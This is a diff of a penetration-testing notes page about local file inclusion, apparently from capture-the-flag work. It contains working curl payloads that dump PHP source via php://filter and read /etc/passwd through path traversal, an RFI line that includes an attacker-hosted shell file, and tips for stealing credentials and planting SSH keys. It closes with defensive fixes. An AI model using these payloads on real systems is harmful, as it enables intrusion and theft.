@@ -6,7 +6,7 @@ run code. ~6 boxes. Reference:
 
 ## Dump source first
 
-An LFI isn't automatically RCE — I read the source to find the execution primitive:
+An LFI isn't automatically RCE — read the source first to find the execution primitive:
 
 ```bash
 curl "http://$TARGET/index.php?file=php://filter/convert.base64-encode/resource=upload.php" | base64 -d
@@ -18,7 +18,7 @@ curl "http://$TARGET/index.php?file=../../../../etc/passwd"      # confirm + fin
 - **Secrets** — read config/DB files for plaintext creds, then auth elsewhere.
 - **`zip://` execution** — point the include at an uploaded ZIP + internal filename when the
   upload dir blocks `.php` (pairs with [file upload](file-upload-bypass.md)).
-- **RFI** — if remote includes are on, include my payload directly:
+- **RFI** — if remote includes are on, include an attacker-hosted payload directly:
   `?file=http://$KALI/shell.txt`.
 - **Key planting** — LFI + a writable path to drop an SSH key for a user.
 
@@ -30,5 +30,3 @@ User input flowing into an include/file path, often with dangerous wrappers and
 **Fix (blue team):** map requests to a server-side allow-list of IDs, not paths;
 canonicalise + confine to a base dir; `allow_url_include=Off`; `open_basedir`; keep secrets
 out of web-reachable files.
-
-*— boaz*
